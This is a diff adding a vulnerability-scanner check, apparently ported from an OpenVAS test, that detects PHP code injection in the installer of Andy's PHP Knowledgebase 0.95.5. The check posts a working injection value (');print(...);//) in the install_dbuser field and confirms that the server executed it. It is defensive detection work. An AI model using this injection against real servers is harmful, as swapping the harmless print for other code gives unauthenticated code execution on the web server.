@@ -1,0 +1,127 @@
+# Andy's PHP Knowledgebase <= 0.95.5 — install/step5.php PHP code injection (no CVE)
+#
+# The installer step install/step5.php of Andy's PHP Knowledgebase 0.95.5 and earlier writes the install_dbuser
+# form field into a PHP configuration file without escaping it, so a value that closes the string and the call
+# ( ');code;// ) is executed whenever the installer page is served.
+#
+# Detection (QoD 97), per candidate install dir (web root, /aphpkb, /kb, /knowledgebase):
+#   0. GET <dir>/install/step5.php must answer 200 (the installer is still present).
+#   1. POST install_dbuser=');print("NOCTIS".(A-B));//&submit=Continue with A and B random six-digit numbers,
+#      then GET step5.php again (the injected code is read back from the configuration file). Only a server that
+#      ran the code prints NOCTIS followed by A-B, a value that is never sent, so a page that reflects the
+#      request cannot match.
+# The injected code only prints a computed number. Because the request makes the installer write PHP code to its
+# configuration file and executes it, the feed is tagged intrusive (category rce).
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_aphpkb_code_exec_vuln.nasl (OID 1.3.6.1.4.1.25623.1.0.902519,
+# GPL-2.0-only). Differences: the NASL injects phpinfo() and matches its page, and falls back to a version
+# check; this feed prints a computed value and reports only on that proof.
+uid: e8f65398-0faa-4171-8bed-250b660c84a0
+name: "Andy's PHP Knowledgebase install/step5.php PHP code execution"
+description: |
+  install/step5.php of Andy's PHP Knowledgebase 0.95.5 and earlier writes the install_dbuser form field into
+  a PHP configuration file without escaping it, which lets an unauthenticated attacker run PHP code on the web
+  server.
+
+  Under the web root and the usual knowledge base paths, the check requests the installer page and, when it
+  answers, posts an install_dbuser value that closes the string and prints NOCTIS followed by the difference of
+  two random numbers, then requests the page again. The finding fires only when that difference is printed,
+  which proves the injected code ran; a page that echoes the request cannot produce it. The code only prints a
+  number.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [aphpkb, knowledgebase, php, rce, code-injection, installer, pre-auth, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/exploits/17031"
+  # OpenVAS/Greenbone NASL 2011/gb_aphpkb_code_exec_vuln.nasl
+
+steps:
+  - id: build
+    action: script
+    code: |
+      let a = rand_int(800000, 999999);
+      let b = rand_int(100000, 299999);
+      #{ want: "NOCTIS" + (a - b),
+         body: "install_dbuser=%27%29%3Bprint%28%22NOCTIS%22.%28" + a + "-" + b + "%29%29%3B%2F%2F&submit=Continue" }
+    store_as: q
+
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/aphpkb", "/kb", "/knowledgebase"]
+      var: adir
+
+  - id: init-post
+    action: set_var
+    var_name: post
+    var_value: {status: 0, body: ""}
+
+  - id: init-back
+    action: set_var
+    var_name: back
+    var_value: {status: 0, body: ""}
+
+  - id: gate
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/install/step5.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: gate
+
+  - id: post
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/install/step5.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "{{q.body}}"
+    condition: "gate.status == 200"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: post
+
+  - id: readback
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/install/step5.php"
+    condition: 'gate.status == 200 && !(type_of(post.body) == "string" && stridx(post.body, q.want) >= 0)'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: back
+
+  - id: check
+    action: script
+    code: |
+      let b1 = if type_of(post.body) == "string" { post.body } else { "" };
+      let b2 = if type_of(back.body) == "string" { back.body } else { "" };
+      #{ ok: gate.status == 200 && ((post.status == 200 && stridx(b1, q.want) >= 0) || (back.status == 200 && stridx(b2, q.want) >= 0)) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Andy's PHP Knowledgebase install/step5.php PHP code execution"
+        description: "install/step5.php of Andy's PHP Knowledgebase executed PHP code injected through the install_dbuser field: the page printed the difference of two random numbers that was computed on the server and never sent, which proves unauthenticated code execution."
+        remediation: "Upgrade Andy's PHP Knowledgebase to 0.95.6 or later and delete the install directory after installation."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{adir}}/install/step5.php with install_dbuser=');print(\"NOCTIS\".(A-B));// returned the server-computed value {{q.want}}"
+      stop: true
